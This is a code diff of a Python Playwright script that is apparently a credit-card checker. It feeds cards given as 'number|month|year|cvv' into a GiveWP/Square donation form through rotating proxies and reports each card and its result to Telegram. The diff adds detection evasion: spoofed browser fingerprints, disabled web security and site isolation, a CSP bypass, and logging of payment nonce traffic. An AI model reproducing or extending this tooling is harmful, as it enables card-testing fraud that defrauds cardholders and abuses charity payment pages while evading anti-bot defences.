@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  sq_fast.py — v4.1 — v3.3 flow + original card_type
+#  sq_fast.py — v5 — v4.1 + anti-detection flags
 # ============================================================
 
 import re, time, json, sys, asyncio
@@ -181,6 +181,53 @@ STEP3_COND = """() => {
 }"""
 
 
+# ── Stealth init script — make headless look like real Chrome ──
+STEALTH_SCRIPT = """
+Object.defineProperty(navigator, 'webdriver', {get: () => undefined});
+Object.defineProperty(navigator, 'plugins', {
+    get: () => [
+        {name: 'PDF Viewer', filename: 'internal-pdf-viewer', description: 'Portable Document Format'},
+        {name: 'Chrome PDF Viewer', filename: 'internal-pdf-viewer', description: 'Portable Document Format'},
+        {name: 'Chromium PDF Viewer', filename: 'internal-pdf-viewer', description: 'Portable Document Format'},
+        {name: 'Microsoft Edge PDF Viewer', filename: 'internal-pdf-viewer', description: 'Portable Document Format'},
+        {name: 'WebKit built-in PDF', filename: 'internal-pdf-viewer', description: 'Portable Document Format'},
+    ]
+});
+Object.defineProperty(navigator, 'languages', {get: () => ['en-US', 'en']});
+Object.defineProperty(navigator, 'hardwareConcurrency', {get: () => 8});
+Object.defineProperty(navigator, 'deviceMemory', {get: () => 8});
+Object.defineProperty(navigator, 'platform', {get: () => 'Win32'});
+Object.defineProperty(navigator, 'vendor', {get: () => 'Google Inc.'});
+Object.defineProperty(navigator, 'maxTouchPoints', {get: () => 0});
+// chrome runtime
+if (!window.chrome) {
+    window.chrome = {runtime: {}, loadTimes: () => {}, csi: () => {}, app: {isInstalled: false}};
+}
+// permissions
+const originalQuery = window.navigator.permissions && window.navigator.permissions.query;
+if (originalQuery) {
+    window.navigator.permissions.query = (parameters) => (
+        parameters.name === 'notifications' ?
+            Promise.resolve({state: Notification.permission}) :
+            originalQuery(parameters)
+    );
+}
+// WebGL vendor
+const getParameter = WebGLRenderingContext.prototype.getParameter;
+WebGLRenderingContext.prototype.getParameter = function(parameter) {
+    if (parameter === 37445) return 'Intel Inc.';
+    if (parameter === 37446) return 'Intel Iris OpenGL Engine';
+    return getParameter(parameter);
+};
+// iframe contentWindow
+Object.defineProperty(HTMLIFrameElement.prototype, 'contentWindow', {
+    get: function() {
+        return window;
+    }
+});
+"""
+
+
 async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                             proxy_dict=None, tg_updates=True):
     t_start = time.time()
@@ -210,36 +257,62 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             await tg(line)
 
     if tg_updates:
-        await tg(f"🚀 square check\ncard: {card_full}\nproxy: {proxy_dict['server'] if proxy_dict else 'direct'}")
+        await tg(f"🚀 square check v5\ncard: {card_full}\nproxy: {proxy_dict['server'] if proxy_dict else 'direct'}")
 
     async with async_playwright() as pw:
+        # Enhanced anti-detection flags
         browser = await pw.chromium.launch(
             headless=True,
-            args=["--no-sandbox", "--disable-setuid-sandbox",
-                  "--disable-dev-shm-usage", "--disable-gpu",
-                  "--disable-blink-features=AutomationControlled",
-                  "--window-size=540,1170"],
+            args=[
+                "--no-sandbox", "--disable-setuid-sandbox",
+                "--disable-dev-shm-usage", "--disable-gpu",
+                "--disable-blink-features=AutomationControlled",
+                "--disable-features=IsolateOrigins,site-per-process",
+                "--disable-web-security",
+                "--disable-site-isolation-trials",
+                "--disable-features=CrossSiteDocumentBlockingAlways,CrossSiteDocumentBlockingIfIsolating",
+                "--window-size=540,1170",
+                "--disable-background-timer-throttling",
+                "--disable-backgrounding-occluded-windows",
+                "--disable-renderer-backgrounding",
+                "--disable-features=Translate,BackForwardCache,AcceptCHFrame,MediaRouter,OptimizationHints",
+                "--enable-features=NetworkService,NetworkServiceInProcess",
+                "--force-color-profile=srgb",
+                "--disable-ipc-flooding-protection",
+                "--disable-popup-blocking",
+                "--disable-prompt-on-repost",
+                "--disable-sync",
+                "--force-device-scale-factor=2",
+            ],
         )
         try:
             ctx_kwargs = dict(
-                user_agent=UA, viewport={"width": 540, "height": 1170},
+                user_agent=UA,
+                viewport={"width": 540, "height": 1170},
                 locale="en-US", timezone_id="America/New_York",
                 device_scale_factor=2, is_mobile=True, has_touch=True,
                 ignore_https_errors=True,
+                # additional stealth
+                permissions=["geolocation", "notifications"],
+                bypass_csp=True,
+                java_script_enabled=True,
+                color_scheme="light",
+                reduced_motion="no-preference",
             )
             if proxy_dict:
                 ctx_kwargs["proxy"] = proxy_dict
             ctx = await browser.new_context(**ctx_kwargs)
+            await ctx.add_init_script(STEALTH_SCRIPT)
+            # extra: bypass webdriver
             await ctx.add_init_script("""
+                Object.defineProperty(navigator, '__proto__', {get: () => undefined});
+                delete navigator.__proto__.webdriver;
                 Object.defineProperty(navigator, 'webdriver', {get: () => undefined});
-                Object.defineProperty(navigator, 'plugins', {get: () => [1,2,3,4,5]});
-                Object.defineProperty(navigator, 'languages', {get: () => ['en-US','en']});
-                Object.defineProperty(navigator, 'hardwareConcurrency', {get: () => 8});
-                Object.defineProperty(navigator, 'deviceMemory', {get: () => 8});
             """)
+
             page = await ctx.new_page()
 
-            captured = {"nonce": None}
+            captured = {"nonce": None, "nonce_response": None, "nonce_request": None}
             response_data = {"checkout_response": None}
 
             async def on_request(req):
@@ -247,12 +320,17 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                     try:
                         post = req.post_data
                         if post:
+                            captured["nonce_request"] = post[:3000]
                             m = re.search(r'"(cnon:[^"]+)"', post)
                             if m: captured["nonce"] = m.group(1)
                     except Exception: pass
 
             async def on_response(resp):
                 try:
+                    if "pci-connect.squareup.com" in resp.url and "card-nonce" in resp.url:
+                        txt = await resp.text()
+                        captured["nonce_response"] = txt[:2000]
+                        log(f"nonce response: {txt[:200]}")
                     if "givewp-route=donate" in resp.url:
                         response_data["checkout_response"] = await resp.text()
                 except Exception: pass
@@ -290,8 +368,6 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             give_frame = await _wait_frame(page, "givewp-route=donation-form-view", 10)
             if not give_frame:
                 log("iframe not found — reloading once")
-                if tg_updates:
-                    await tg("↻ reload (iframe not found)")
                 try:
                     await page.reload(wait_until="domcontentloaded", timeout=45_000)
                 except Exception as e:
@@ -322,7 +398,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                     break
             await _t("amount", t0)
 
-            # donate — _click_with_wait (working in v3.3)
+            # donate
             t0 = time.time()
             donate_clicked = await _click_with_wait(
                 give_frame,
@@ -358,7 +434,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 await _fill_fast(give_frame, sel, val)
             await _t("name_fill", t0)
 
-            # continue — _click_with_wait
+            # continue
             t0 = time.time()
             cont_clicked = await _click_with_wait(
                 give_frame,
@@ -372,7 +448,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 result["elapsed"] = round(time.time() - t_start, 2)
                 return result
 
-            # step3 — with retry
+            # step3
             t0 = time.time()
             step3_ok = False
             try:
@@ -393,8 +469,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                     )
                     await give_frame.wait_for_function(STEP3_COND, timeout=10_000, polling=150)
                     step3_ok = True
-                except Exception:
-                    pass
+                except Exception: pass
             await _t("step3_wait", t0, extra=f"(ok={step3_ok})")
             if not step3_ok:
                 result["message"] = "step3 not reached"
@@ -443,7 +518,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 result["elapsed"] = round(time.time() - t_start, 2)
                 return result
 
-            # card fill — ORIGINAL approach: locator.click() + keyboard.type(delay=60)
+            # card fill — ORIGINAL approach
             t0 = time.time()
 
             async def type_card(selectors, value, delay=60):
@@ -480,7 +555,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 except Exception: continue
             await _t("card_type", t0)
 
-            # nonce wait — 15s
+            # nonce wait — 20s (more time for stealth to work)
             t0 = time.time()
             nonce_ok = False
             try:
@@ -489,7 +564,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                         if (inp.name && inp.name.includes('square-card-nonce') && inp.value) return true;
                     }
                     return false;
-                }""", timeout=15_000, polling=150)
+                }""", timeout=20_000, polling=150)
                 nonce_ok = True
                 val = await give_frame.evaluate("""() => {
                     for (const inp of document.querySelectorAll('input')) {
@@ -500,12 +575,22 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 if val: captured["nonce"] = val
             except Exception: pass
             await _t("nonce_wait", t0, extra=f"(ok={nonce_ok})")
+
+            # log nonce diagnostics
             if not nonce_ok:
+                log(f"nonce_request: {str(captured.get('nonce_request'))[:500]}")
+                log(f"nonce_response: {str(captured.get('nonce_response'))[:500]}")
+                if tg_updates:
+                    await tg(
+                        f"❌ nonce fail\n"
+                        f"req: {str(captured.get('nonce_request'))[:1000]}\n"
+                        f"resp: {str(captured.get('nonce_response'))[:1000]}"
+                    )
                 result["message"] = "nonce not generated"
                 result["elapsed"] = round(time.time() - t_start, 2)
                 return result
 
-            # submit — _click_with_wait
+            # submit
             t0 = time.time()
             submitted = await _click_with_wait(
                 give_frame,
@@ -610,7 +695,7 @@ async def check_with_rotation(card_full, tg_updates=True):
 
 
 async def main():
-    card = sys.argv[1] if len(sys.argv) > 1 else "5143773755036596|12|2029|452"
+    card = sys.argv[1] if len(sys.argv) > 1 else "4111111111111111|12|2027|123"
     res = await check_with_rotation(card, tg_updates=True)
     print(f"\n[RESULT] {res['status']} | {res['message']} | {res['elapsed']}s", flush=True)
     print("[TIMINGS]:", flush=True)
